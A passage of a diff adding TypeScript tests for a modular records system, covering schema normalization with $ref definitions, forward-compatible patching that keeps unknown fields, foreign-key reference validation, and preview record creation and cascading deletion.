+          moduleUri: bookmarks.definition.module,
+          modulePath: 'bookmark',
+          contextId: bookmarkRows[i].contextId,
+        },
+      ]);
+      // Intra-module join: bookmarks#folder/entry.bookmark replaces placeholder "example-record" with real bookmark CID.
+      assert.equal(folderEntryRows[i].data.bookmark.recordId, bookmarkRows[i].id);
+      assert.equal(folderEntryRows[i].data.bookmark.moduleUri, bookmarks.definition.module);
+      assert.equal(folderEntryRows[i].data.bookmark.modulePath, 'bookmark');
+      assert.equal(folderEntryRows[i].data.bookmark.contextId, bookmarkRows[i].contextId);
+    }
+
+    // 2. Upgraded normalizeRecordForSchema: $ref, empty optional {} and null pruning, and user-statement source default.
+    const schemaWithRefs = {
+      type: 'object',
+      required: ['title', 'source'],
+      additionalProperties: false,
+      definitions: {
+        money: {
+          type: 'object',
+          required: ['amount', 'currency'],
+          additionalProperties: false,
+          properties: {
+            amount: { type: 'number' },
+            currency: { type: 'string' },
+          },
+        },
+        sourceDef: {
+          type: 'object',
+          required: ['kind', 'observedAt'],
+          additionalProperties: false,
+          properties: {
+            kind: { type: 'string', enum: ['user-statement', 'import'] },
+            observedAt: { type: 'string', format: 'date-time' },
+          },
+        },
+      },
+      properties: {
+        title: { type: 'string' },
+        budget: { $ref: '#/definitions/money' },
+        notes: { type: 'string' },
+        tags: { type: 'array', items: { type: 'string' } },
+        source: { $ref: '#/definitions/sourceDef' },
+      },
+    };
+    const normalized = normalizeRecordForSchema(
+      {
+        title: 'Trip',
+        budget: { amount: '', currency: '' },
+        notes: null,
+        tags: ['summer', '', null],
+      },
+      schemaWithRefs,
+      undefined,
+      '2026-07-01T12:00:00.000Z',
+    );
+    assert.deepEqual(normalized, {
+      title: 'Trip',
+      tags: ['summer'],
+      source: { kind: 'user-statement', observedAt: '2026-07-01T12:00:00.000Z' },
+    });
+
+    const normalizedWithBudget = normalizeRecordForSchema(
+      {
+        title: 'Trip',
+        budget: { amount: '450.5', currency: 'USD' },
+      },
+      schemaWithRefs,
+      undefined,
+      '2026-07-01T12:00:00.000Z',
+    );
+    assert.deepEqual(normalizedWithBudget.budget, { amount: 450.5, currency: 'USD' });
+
+    // 3. Forward-compatible patch preserves untouched unknown fields added by additive in-place module upgrades.
+    const existingLive = {
+      title: 'Trip',
+      notes: 'Old note',
+      priority: 'high', // Added in a newer additive schema revision unknown to this app.
+      source: { kind: 'user-statement', observedAt: '2026-07-01T12:00:00.000Z' },
+    };
+    const patched = prepareForwardCompatiblePatch(
+      existingLive,
+      { notes: 'Updated note' },
+      schemaWithRefs,
+      undefined,
+      { mode: 'merge', nowIso: '2026-07-02T12:00:00.000Z' },
+    );
+    assert.equal('priority' in patched.toValidate, false);
+    assert.equal(patched.toWrite.priority, 'high');
+    assert.equal(patched.toWrite.notes, 'Updated note');
+    assert.equal(patched.toWrite.title, 'Trip');
+    // Brand-new hallucinated field stays in toValidate so strict schema validation rejects it.
+    const invalidPatch = prepareForwardCompatiblePatch(
+      existingLive,
+      { bogusField: 123 },
+      schemaWithRefs,
+      undefined,
+      { mode: 'merge' },
+    );
+    assert.equal(invalidPatch.toValidate.bogusField, 123);
+
+    // 4. Live/demo briand-ref integrity validation catches dangling foreign keys & self-references.
+    const refSchema = {
+      type: 'object',
+      properties: {
+        entryId: { type: 'string' },
+        categoryId: { type: 'string', $comment: 'briand-ref:category.categoryId' },
+        parentEntryId: { type: 'string', $comment: 'briand-ref:entry.entryId' },
+      },
+    };
+    const lookup = async (targetType: string, targetField: string) => {
+      if (targetType === 'category' && targetField === 'categoryId') return new Set(['cat-1', 'cat-2']);
+      if (targetType === 'entry' && targetField === 'entryId') return new Set(['ent-1']);
+      return new Set<string>();
+    };
+    await validateBriandRefs({ entryId: 'ent-2', categoryId: 'cat-1', parentEntryId: 'ent-1' }, refSchema, lookup, undefined, 'entry');
+    await assert.rejects(
+      validateBriandRefs({ entryId: 'ent-2', categoryId: 'cat-missing' }, refSchema, lookup, undefined, 'entry'),
+      /category\.categoryId "cat-missing" was not found/,
+    );
+    await assert.rejects(
+      validateBriandRefs({ entryId: 'ent-1', categoryId: 'cat-1', parentEntryId: 'ent-1' }, refSchema, lookup, undefined, 'entry'),
+      /cannot reference this record itself/,
+    );
+
+    // 5. Preview mutations generate valid base32lower CIDv1 IDs and support cascading delete.
+    const demoStore: Record<string, any[]> = structuredClone(fixtures);
+    const created = writePreviewRecord(
+      demoStore,
+      'records.create',
+      { path: 'goal', immutable: false },
+      { module: goals.definition.module, path: 'goal', data: { name: 'Learn Rust', state: 'active' } },
+    );
+    assert.match(created.recordId, SYNTHETIC_CID_RE);
+    const createdChild = writePreviewRecord(
+      demoStore,
+      'records.create',
+      { path: 'goal/progress', parentPath: 'goal', immutable: false },
+      {
+        module: goals.definition.module,
+        path: 'goal/progress',
+        parentContextId: created.contextId,
+        data: { recordedAt: '2026-07-01T12:00:00Z' },
+      },
+    );
+    assert.match(createdChild.recordId, SYNTHETIC_CID_RE);
+    deletePreviewRecord(demoStore, goals.definition.module, { path: 'goal', immutable: false }, created.recordId, true);
+    assert.equal(demoStore[`${goals.definition.module}#goal`].some(r => r.id === created.recordId), false);
+    assert.equal(demoStore[`${goals.definition.module}#goal/progress`].some(r => r.id === createdChild.recordId), false);
   } finally {
     await rm(dir, { recursive: true, force: true });
   }
